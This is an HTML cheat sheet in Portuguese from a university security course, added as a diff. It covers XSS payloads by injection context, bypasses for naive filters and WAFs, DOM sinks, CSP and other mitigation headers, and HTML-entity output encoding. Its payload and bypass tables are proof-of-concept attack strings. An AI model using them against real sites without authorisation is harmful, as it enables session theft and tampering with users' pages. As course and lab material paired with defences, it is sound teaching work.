@@ -1,0 +1,369 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<title>Cheat Sheet — XSS: payloads, bypass e headers de mitigação</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.css">
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.js"></script>
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/contrib/auto-render.min.js" onload="renderMathInElement(document.body, {delimiters: [{left: '$$', right: '$$', display: true}, {left: '$', right: '$', display: false}]});"></script>
+<style>
+/* Segurança da Informação — shared lesson stylesheet, Tufte-inspired */
+:root {
+  --ink: #1a1a1a;
+  --paper: #fdfbf7;
+  --rule: #d8d2c4;
+  --accent: #8a1f11;
+  --code-bg: #f4f1e8;
+  --muted: #6b6559;
+  --ok: #2f6f4e;
+  --bad: #b8341f;
+  --sans: -apple-system, "Segoe UI", Helvetica, Arial, sans-serif;
+  --serif: "Iowan Old Style", "Palatino Linotype", Palatino, Georgia, serif;
+  --mono: "SF Mono", Menlo, Consolas, monospace;
+}
+* { box-sizing: border-box; }
+body {
+  background: var(--paper);
+  color: var(--ink);
+  font-family: var(--serif);
+  font-size: 19px;
+  line-height: 1.55;
+  padding: 3rem 0 6rem;
+}
+h1, h2, h3 { font-family: var(--sans); font-weight: 700; line-height: 1.2; }
+h1 { font-size: 2.1rem; border-bottom: 3px solid var(--ink); padding-bottom: .4rem; margin-bottom: .3rem; }
+.kicker { font-family: var(--sans); text-transform: uppercase; letter-spacing: .08em; font-size: .78rem; color: var(--muted); margin-bottom: .4rem; }
+h2 { font-size: 1.4rem; margin-top: 2.4rem; border-bottom: 1px solid var(--rule); padding-bottom: .2rem; }
+h3 { font-size: 1.1rem; margin-top: 1.6rem; color: var(--accent); }
+p, li { max-width: 68ch; }
+p, ul, ol, blockquote, pre { margin: 0 0 1.15em; }
+ul, ol { padding-left: 1.4em; }
+ul { list-style: disc; }
+ol { list-style: decimal; }
+li { margin-bottom: .3em; }
+li > ul, li > ol { margin-top: .3em; margin-bottom: 0; }
+a { color: var(--accent); }
+code, pre { font-family: var(--mono); font-size: .88em; }
+code { background: var(--code-bg); padding: .1em .35em; border-radius: 3px; }
+pre { background: var(--code-bg); padding: 1rem; overflow-x: auto; border-left: 3px solid var(--accent); border-radius: 3px; }
+pre code { background: none; padding: 0; }
+blockquote { border-left: 3px solid var(--rule); margin-left: 0; padding-left: 1rem; color: var(--muted); font-style: italic; }
+.sidenote, .marginnote {
+  font-size: .9rem; line-height: 1.5; color: var(--muted); font-family: var(--sans);
+  border-left: 3px solid var(--accent); background: var(--code-bg);
+  padding: .7rem 1rem; border-radius: 4px; margin: 1rem 0;
+}
+table { border-collapse: collapse; width: 100%; margin: 1.2rem 0; font-size: .92rem; }
+th, td { border: 1px solid var(--rule); padding: .5rem .7rem; text-align: left; vertical-align: top; }
+th { background: var(--code-bg); font-family: var(--sans); }
+.callout {
+  border: 1px solid var(--rule); border-left: 4px solid var(--accent);
+  background: var(--code-bg); padding: .9rem 1.1rem; border-radius: 4px; margin: 1.4rem 0;
+}
+.callout.warn { border-left-color: #b8860b; }
+.callout.win { border-left-color: #2f6f4e; }
+.source { font-family: var(--sans); font-size: .8rem; color: var(--muted); }
+.nav {
+  font-family: var(--sans); font-size: .85rem; display: flex; justify-content: space-between;
+  border-top: 1px solid var(--rule); margin-top: 3rem; padding-top: 1rem; color: var(--muted);
+}
+.nav a { text-decoration: none; }
+.ask-teacher {
+  font-family: var(--sans); font-size: .85rem; color: var(--muted);
+  border: 1px dashed var(--rule); padding: .7rem 1rem; border-radius: 4px; margin-top: 2rem;
+}
+.quiz { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.quiz summary { font-family: var(--sans); cursor: pointer; font-weight: 600; }
+.quiz .answer { margin-top: .6rem; padding-top: .6rem; border-top: 1px dashed var(--rule); }
+
+
+/* --- exam-prep components (adotado do workspace de Machine Learning) --- */
+.toc { background: #f6f4ee; border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.4rem; margin: 1.5rem 0; }
+.toc h3 { margin-top: 0; font-size: .8rem; text-transform: uppercase; letter-spacing: .04em; color: var(--muted); font-family: var(--sans); }
+.toc ol { margin: 0; padding-left: 1.2rem; }
+.toc li { margin-bottom: .2rem; }
+.steps { counter-reset: step; list-style: none; padding-left: 0; }
+.steps li { counter-increment: step; margin-bottom: .6rem; padding-left: 2.2rem; position: relative; }
+.steps li::before {
+  content: counter(step);
+  position: absolute; left: 0; top: 0;
+  width: 1.6rem; height: 1.6rem; border-radius: 50%;
+  background: var(--accent); color: #fff;
+  font-size: .8rem; font-weight: 700; font-family: var(--sans);
+  display: flex; align-items: center; justify-content: center;
+}
+.pegadinha { border-left: 3px solid var(--bad); padding-left: .8rem; margin: .8rem 0; font-size: .92rem; }
+.reconhecer { background: #eef6ee; border-left: 3px solid var(--ok); padding: .6rem .9rem; margin: .8rem 0; font-size: .92rem; border-radius: 4px; }
+.circulo { display: inline-block; border: 2px solid var(--accent); border-radius: 50%; padding: .05em .55em; font-weight: 700; line-height: 1.6; }
+.calc-problem { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.calc-problem .prompt { font-family: var(--sans); font-weight: 700; font-size: .88rem; color: var(--muted); margin-bottom: .6rem; }
+.calc-problem .origem { font-size: .85rem; color: var(--muted); font-style: italic; margin-bottom: .6rem; }
+.calc-problem .model-answer { font-size: .95rem; }
+</style>
+</head>
+<body>
+<nav id="teach-sidebar" class="fixed inset-y-0 left-0 z-50 hidden w-72 overflow-y-auto bg-neutral-900 px-3 py-4 lg:block">
+<div class="mb-4 px-2">
+<div class="text-[11px] font-semibold uppercase tracking-wider text-neutral-500">Segurança da Informação</div>
+<a href="../MISSION.md" class="text-[11px] text-neutral-500 hover:text-neutral-300">Mission / Resources &rarr;</a>
+</div>
+<div class="mb-1 px-2 text-[11px] font-semibold uppercase tracking-wider text-amber-500">AV1 — Aplicações Web</div>
+<a href="../lessons/0001-motivacao-panorama-seguranca-cibernetica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">01. Motivação e panorama</a>
+
+<a href="../lessons/0002-protocolo-http.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">02. Protocolo HTTP</a>
+
+<a href="../lessons/0003-criptografia-simetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">03. Criptografia simétrica</a>
+
+<a href="../lessons/0004-criptografia-assimetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">04. Criptografia assimétrica</a>
+
+<a href="../lessons/0005-simetrica-vs-assimetrica-hibrido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">05. Simétrica vs. assimétrica</a>
+
+<a href="../lessons/0006-tls-handshake-certificados.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">06. TLS: handshake e certificados</a>
+
+<a href="../lessons/0007-hsts-e-hardening-https.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">07. HSTS e hardening HTTPS</a>
+
+<a href="../lessons/0008-falhas-gerenciamento-sessao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">08. Falhas de gerenciamento de sessão</a>
+
+<a href="../lessons/0009-falhas-mecanismo-autenticacao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">09. Falhas de autenticação</a>
+
+<a href="../lessons/0010-falhas-controle-acesso.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">10. Falhas de controle de acesso</a>
+
+<a href="../lessons/0011-xss-parte-1-refletido-persistido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">11. XSS — Parte 1</a>
+
+<a href="../lessons/0012-xss-parte-2-dom-based.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">12. XSS — Parte 2 (DOM)</a>
+
+<a href="../lessons/0013-csrf-e-cors.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">13. CSRF e CORS</a>
+
+<a href="../lessons/0014-sql-injection-parte-1-union-error.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">14. SQLi — Parte 1</a>
+
+<a href="../lessons/0015-sql-injection-parte-2-blind.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">15. SQLi — Parte 2 (Blind)</a>
+
+<a href="../lessons/0016-injecao-xml-xxe.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">16. Injeção de XML (XXE)</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-neutral-500">AV2 — em breve</div>
+<p class="px-2 text-[12px] text-neutral-600 italic">Corrupção de memória fica para depois.</p>
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-sky-500">Simulados (V/F)</div>
+<a href="../simulados/simulado-2026-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2026.1 (gabarito real)</a>
+
+<a href="../simulados/simulado-2025-2.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.2 (gabarito oficial)</a>
+
+<a href="../simulados/simulado-2025-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.1</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-emerald-500">Referência rápida</div>
+<a href="http-taxonomia-vulnerabilidades-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">HTTP: taxonomia de vulnerabilidades</a>
+
+<a href="tls-https-hsts-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">TLS / HTTPS / HSTS</a>
+
+<a href="sessao-autenticacao-controle-acesso-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">Sessão / Auth / Controle de acesso</a>
+
+<a href="xss-cheat-sheet.html" data-current='1' class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XSS</a>
+
+<a href="csrf-cors-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">CSRF / CORS</a>
+
+<a href="sql-injection-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">SQL Injection</a>
+
+<a href="xxe-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XXE</a>
+
+</nav>
+<button id="teach-sidebar-toggle" class="fixed left-3 top-3 z-50 rounded bg-neutral-900 px-3 py-2 text-xs text-white lg:hidden">&#9776; Lições</button>
+<script>
+(function(){
+  var sb = document.getElementById('teach-sidebar');
+  var btn = document.getElementById('teach-sidebar-toggle');
+  btn.addEventListener('click', function(){ sb.classList.toggle('hidden'); });
+  var here = location.pathname.split('/').pop();
+  document.querySelectorAll('#teach-sidebar a.sidebar-link').forEach(function(a){
+    var target = a.getAttribute('href').split('/').pop();
+    if (target === here) { a.classList.add('bg-neutral-700','text-white','font-semibold'); }
+  });
+})();
+</script>
+<div class="lg:pl-72"><div class="mx-auto max-w-[1100px] px-4 sm:px-8 lg:px-12">
+
+
+<p class="kicker">Referência · Aulas 11–12 · Cross-Site Scripting</p>
+<h1>XSS — Payloads por contexto, bypass de filtros e headers de mitigação</h1>
+
+<p class="callout">
+Referência rápida para consulta durante labs/pentest — não é lição de teoria (ver
+<a href="../lessons/0011-xss-parte-1-refletido-persistido.html">Aula 11</a> e
+<a href="../lessons/0012-xss-parte-2-dom-based.html">Aula 12</a> para o porquê de cada coisa). Todo payload aqui
+já foi usado ou é variação direta do que você usou nos labs do PortSwigger Academy.
+</p>
+
+<div class="toc">
+<h3>Nesta referência</h3>
+<ol>
+<li><a href="#payloads-contexto">Payloads clássicos por contexto de injeção</a></li>
+<li><a href="#sinks-dom">Sinks DOM-based e a source típica que os alimenta</a></li>
+<li><a href="#bypass-filtros">Bypass de filtros comuns</a></li>
+<li><a href="#headers-mitigacao">Headers de mitigação</a></li>
+<li><a href="#html-entities">HTML Entities — tabela de referência para encoding de saída</a></li>
+</ol>
+</div>
+
+<div class="reconhecer">
+<strong>Onde XSS se encaixa:</strong> XSS = injeção de HTML/JavaScript no cliente — a variante mais comum de
+injeção no lado do cliente, mas não a única (o slide oficial também cita <strong>injeção de CSS</strong> como
+categoria própria do lado do cliente, sem cobertura dedicada nesta workspace). Taxonomia completa e definições
+oficiais do professor na <a href="../lessons/0011-xss-parte-1-refletido-persistido.html#taxonomia">Aula 11</a>.
+</div>
+
+<div class="reconhecer">
+<strong>Reconhecer rápido:</strong> sink = qualquer função/propriedade que interpreta string como HTML/JS
+(<code>eval</code>, <code>innerHTML</code>, <code>document.write</code>, atribuição a
+<code>href</code>/<code>location</code>). Source = qualquer valor sob controle do atacante que chega até lá sem
+sanitização (<code>location.*</code>, <code>document.cookie</code>, <code>postMessage</code>, etc.). Teoria
+completa na <a href="../lessons/0012-xss-parte-2-dom-based.html">Aula 12</a>.
+</div>
+
+<div class="pegadinha">
+<strong>Pegadinha:</strong> um filtro que bloqueia <code>&lt;script&gt;</code> não é proteção — é só uma barreira
+contra a variante mais óbvia (ver seção 3). E "refletido" não é sinônimo de "menos grave": classifique pelo
+alcance real do achado (ver <a href="../lessons/0011-xss-parte-1-refletido-persistido.html">Aula 11</a>), não pelo
+rótulo da categoria.
+</div>
+
+<h2 id="payloads-contexto">1. Payloads clássicos por contexto de injeção</h2>
+
+<h3>1.1 Corpo HTML (contexto usado nos seus labs refletido/stored)</h3>
+<pre><code>&lt;script&gt;alert(1)&lt;/script&gt;
+&lt;img src=x onerror=alert(1)&gt;
+&lt;svg onload=alert(1)&gt;
+&lt;iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;"&gt;&lt;/iframe&gt;
+&lt;body onload=alert(1)&gt;
+&lt;details open ontoggle=alert(1)&gt;
+&lt;input autofocus onfocus=alert(1)&gt;</code></pre>
+<p class="source">Alternativas a &lt;script&gt; são necessárias quando essa tag específica é filtrada/bloqueada, ou quando o sink (ex.: innerHTML) descarta &lt;script&gt; no parsing.</p>
+
+<h3>1.2 Valor de atributo HTML</h3>
+<pre><code>"&gt;&lt;script&gt;alert(1)&lt;/script&gt;
+"&gt;&lt;img src=x onerror=alert(1)&gt;
+" autofocus onfocus=alert(1) x="
+' onmouseover='alert(1)</code></pre>
+<p>Estratégia: primeiro fechar a aspa/tag atual (<code>"&gt;</code> ou <code>'</code>), depois injetar novo elemento ou handler de evento. Se aspas forem filtradas, testar sem aspas (<code>onfocus=alert(1)</code> nu, se o parser aceitar).</p>
+
+<h3>1.3 Dentro de string JavaScript (contexto do lab "Reflected DOM XSS" com <code>eval</code>)</h3>
+<pre><code>";alert(1)//
+\"};alert(1)//        // usado quando o servidor escapa " mas não escapa \
+'-alert(1)-'
+&lt;/script&gt;&lt;script&gt;alert(1)&lt;/script&gt;   // se cair fora de string, dentro de &lt;script&gt;...&lt;/script&gt; literal</code></pre>
+<div class="calc-problem">
+<div class="prompt">Exemplo resolvido — bypass de escaping incompleto em contexto string JS</div>
+<div class="origem">De onde vem: lab "Reflected DOM XSS" do PortSwigger Academy — o servidor escapa aspas duplas ao
+ecoar o valor dentro de uma tag &lt;script&gt;, mas não escapa a própria barra invertida.</div>
+<div class="model-answer">
+<p>Payload: <code>\"};alert(1)//</code></p>
+<p>
+<span class="circulo">1</span> <code>\</code> consome o caractere de escape que o servidor insere antes da aspa,
+devolvendo a aspa como funcional. <span class="circulo">2</span> <code>};alert(1)//</code> fecha o statement JS
+atual, injeta a chamada e comenta o restante da linha original.
+</p>
+</div>
+</div>
+
+<h3>1.4 URL / atributo <code>href</code> ou <code>src</code></h3>
+<pre><code>javascript:alert(1)
+javascript:alert(document.cookie)
+javascript:/**/alert(1)          // comentário para driblar filtros ingênuos de espaço
+data:text/html,&lt;script&gt;alert(1)&lt;/script&gt;   // em contextos que aceitam data: (ex.: iframe src)</code></pre>
+
+<ol class="steps">
+<li>Identifique o contexto onde a entrada aterrissa (HTML, atributo, string JS, URL).</li>
+<li>Escolha o payload da tabela correspondente (1.1–1.4) para aquele contexto.</li>
+<li>Se o payload não executar, verifique filtro/encoding aplicado e tente a tabela de bypass (seção 3).</li>
+<li>Confirme execução com <code>alert</code>/<code>confirm</code> antes de escalar para exfiltração real.</li>
+</ol>
+
+<h2 id="sinks-dom">2. Sinks DOM-based e a source típica que os alimenta</h2>
+<table>
+<tr><th>Sink</th><th>Executa <code>&lt;script&gt;</code>?</th><th>Vetor típico</th></tr>
+<tr><td><code>document.write()</code>/<code>writeln()</code></td><td>Sim</td><td>fechar tag/atributo atual: <code>"&gt; &lt;img src=x onerror=alert(1)&gt;</code></td></tr>
+<tr><td><code>innerHTML</code>/<code>outerHTML</code></td><td>Não (parser descarta)</td><td>handler de evento em outra tag: <code>&lt;img src=x onerror=alert(1)&gt;</code>, <code>&lt;svg onload=alert(1)&gt;</code></td></tr>
+<tr><td><code>insertAdjacentHTML()</code></td><td>Não</td><td>mesmo padrão de innerHTML</td></tr>
+<tr><td><code>eval()</code>/<code>Function()</code>/<code>setTimeout("str")</code></td><td>Executa qualquer JS</td><td>quebrar string: <code>";alert(1)//</code> ou <code>\"};alert(1)//</code></td></tr>
+<tr><td><code>location.href</code>/<code>.assign</code>/<code>.replace</code>, atributo <code>href</code> via jQuery</td><td>Via esquema</td><td><code>javascript:alert(document.cookie)</code></td></tr>
+</table>
+
+<h2 id="bypass-filtros">3. Bypass de filtros comuns</h2>
+<table>
+<tr><th>Filtro ingênuo</th><th>Bypass</th></tr>
+<tr><td>Remove/bloqueia literal <code>&lt;script&gt;</code></td><td>Usar tag alternativa com handler de evento: <code>&lt;img onerror&gt;</code>, <code>&lt;svg onload&gt;</code>, <code>&lt;body onload&gt;</code></td></tr>
+<tr><td>Case-sensitive na palavra <code>script</code></td><td><code>&lt;ScRiPt&gt;</code>, <code>&lt;SCRIPT&gt;</code> — parser HTML é case-insensitive para nomes de tag</td></tr>
+<tr><td>Bloqueia palavra <code>alert</code></td><td><code>top['al'+'ert'](1)</code>, <code>window['ale'+'rt'](1)</code>, usar <code>confirm(1)</code>/<code>prompt(1)</code> como PoC equivalente</td></tr>
+<tr><td>Remove aspas duplas</td><td>Usar aspas simples, ou template literal com crase, ou nenhuma aspa quando o parser aceitar atributo nu</td></tr>
+<tr><td>Escapa <code>"</code> mas não <code>\</code></td><td>Injetar <code>\</code> antes da posição de fechamento para "consumir" o escape do servidor e devolver a aspa como funcional (visto no lab Reflected DOM XSS)</td></tr>
+<tr><td>Bloqueia <code>javascript:</code> em minúsculo</td><td><code>JaVaScRiPt:</code>, ou inserir tab/newline no meio: <code>java&#9;script:</code> (alguns parsers de URI ignoram whitespace controlado)</td></tr>
+<tr><td>Regex remove <code>&lt;script&gt;...&lt;/script&gt;</code> uma vez, não recursivo</td><td><code>&lt;scr&lt;script&gt;ipt&gt;alert(1)&lt;/scr&lt;/script&gt;ipt&gt;</code> — a remoção do &lt;script&gt; interno "recompõe" a tag externa</td></tr>
+<tr><td>WAF/filtro de payload conhecido (lista de assinaturas)</td><td>Testar remoção incremental de partes do payload para mapear o que é detectado, depois recompor com sintaxe equivalente não listada (técnica descrita no artigo da Tempest/SideChannel)</td></tr>
+</table>
+
+<h2 id="headers-mitigacao">4. Headers de mitigação</h2>
+<table>
+<tr><th>Header</th><th>Status</th><th>Efeito</th></tr>
+<tr><td><code>Content-Security-Policy</code></td><td>Padrão atual, recomendado</td><td>Allowlist de origens por tipo de recurso, imposta pelo navegador. Ver diretivas abaixo.</td></tr>
+<tr><td><code>X-XSS-Protection: 1; mode=block</code></td><td>Legado / removido dos navegadores modernos (Chrome, Edge)</td><td>Heurística de detecção de XSS refletido; nunca cobriu stored/DOM-based; hoje relevante só para suporte a browsers muito antigos.</td></tr>
+<tr><td><code>Set-Cookie: ...; HttpOnly</code></td><td>Recomendado</td><td>Impede leitura do cookie via <code>document.cookie</code> — mitiga o sintoma "roubo de sessão", não a causa do XSS.</td></tr>
+<tr><td><code>Set-Cookie: ...; SameSite=Lax/Strict</code></td><td>Recomendado</td><td>Reduz uso do cookie roubado/da sessão em requisições cross-site forjadas (mais relevante para CSRF, mas relevante como camada extra).</td></tr>
+<tr><td><code>X-Content-Type-Options: nosniff</code></td><td>Recomendado</td><td>Impede que o navegador reinterprete uma resposta não-HTML como HTML/JS por MIME sniffing — fecha um vetor indireto de XSS via upload de arquivo.</td></tr>
+</table>
+
+<h3>Diretivas de CSP relevantes contra XSS</h3>
+<pre><code>Content-Security-Policy:
+  default-src 'self';
+  script-src 'self' 'nonce-RANDOMVALUEPERRESPONSE';
+  object-src 'none';
+  base-uri 'self';
+  frame-ancestors 'self'</code></pre>
+<table>
+<tr><th>Diretiva</th><th>Por que importa contra XSS</th></tr>
+<tr><td><code>script-src 'self'</code> (sem <code>'unsafe-inline'</code>)</td><td>Bloqueia <code>&lt;script&gt;</code> inline injetado e handlers de evento (<code>onerror=</code>, etc.)</td></tr>
+<tr><td>Ausência de <code>'unsafe-eval'</code></td><td>Bloqueia <code>eval()</code>, <code>Function()</code>, <code>setTimeout</code>/<code>setInterval</code> com string</td></tr>
+<tr><td><code>object-src 'none'</code></td><td>Fecha vetores de plugin (Flash/Java legado) usados historicamente para bypass de CSP</td></tr>
+<tr><td><code>base-uri 'self'</code></td><td>Impede injeção de <code>&lt;base href=...&gt;</code> para sequestrar URLs relativas da página</td></tr>
+<tr><td><code>script-src 'nonce-...'</code> ou <code>'sha256-...'</code></td><td>Permite scripts inline legítimos sem abrir mão da proteção — script injetado pelo atacante não tem o nonce/hash correto</td></tr>
+</table>
+
+<h2 id="html-entities">5. HTML Entities — tabela de referência para encoding de saída</h2>
+<p>
+O slide oficial da disciplina nomeia diretamente esta técnica como <strong>HTML Entities</strong> — é a mitigação
+estrutural para XSS refletido/persistido em contexto de corpo HTML e valor de atributo (teoria completa e
+contexto histórico na <a href="../lessons/0011-xss-parte-1-refletido-persistido.html#html-entities">Aula 11</a>).
+</p>
+<table>
+<tr><th>Caractere</th><th>Entidade nomeada</th><th>Entidade numérica</th><th>Por que precisa ser escapado</th></tr>
+<tr><td><code>&lt;</code></td><td><code>&amp;lt;</code></td><td><code>&amp;#60;</code></td><td>Abre uma tag — sem escapar, qualquer entrada com <code>&lt;</code> pode iniciar marcação nova.</td></tr>
+<tr><td><code>&gt;</code></td><td><code>&amp;gt;</code></td><td><code>&amp;#62;</code></td><td>Fecha uma tag.</td></tr>
+<tr><td><code>&amp;</code></td><td><code>&amp;amp;</code></td><td><code>&amp;#38;</code></td><td>Inicia uma referência de entidade — sem escapar, um <code>&amp;lt;</code> literal presente no dado do usuário confundiria o parser de entidades.</td></tr>
+<tr><td><code>"</code></td><td><code>&amp;quot;</code></td><td><code>&amp;#34;</code></td><td>Fecha valor de atributo delimitado por aspas duplas.</td></tr>
+<tr><td><code>'</code></td><td>sem nome universal em HTML4/HTML5 — usar a numérica</td><td><code>&amp;#39;</code></td><td>Fecha valor de atributo delimitado por aspas simples.</td></tr>
+</table>
+<p>
+Encoding de entidade sozinho não é suficiente para todos os contextos: dentro de string JavaScript ou de URL
+(seções 1.3/1.4 acima) o dado precisa de uma função de escaping específica daquele contexto (ex.: escaping de
+string JS, <code>encodeURIComponent</code>), não HTML entity encoding — que só neutraliza a interpretação como
+marcação HTML.
+</p>
+
+<p class="source">
+Fontes: slide oficial da disciplina <strong>0x06 — Injeção de HTML/JS (aka XSS)</strong> (nome "HTML Entities" e
+taxonomia cliente/servidor, lido integralmente nesta auditoria via <code>pypdf</code>); PortSwigger Web Security
+Academy (Cross-site scripting, DOM-based vulnerabilities, Content Security Policy);
+OWASP XSS Prevention Cheat Sheet; MDN Web Docs (Content-Security-Policy, javascript: URI scheme); Tempest/SideChannel
+(2022); labs próprios resolvidos (ver <code>Downloads/Segurança/Port Swigger XSS/</code>).
+<em>Bypass de filtro por regex não-recursiva e truques de encoding de javascript: URI não foram verificados
+contra a documentação viva nesta sessão (WebFetch indisponível) — validar contra PortSwigger XSS cheat sheet
+(<a href="https://portswigger.net/web-security/cross-site-scripting/cheat-sheet">portswigger.net/.../cheat-sheet</a>)
+antes de usar como referência de prova.</em>
+</p>
+
+<div class="nav">
+<a href="../lessons/0011-xss-parte-1-refletido-persistido.html">&larr; Aula 11: XSS — Parte 1</a>
+<a href="../lessons/0012-xss-parte-2-dom-based.html">Aula 12: XSS — Parte 2 &rarr;</a>
+</div>
+
+</div>
+</div>
+</body>
+</html>
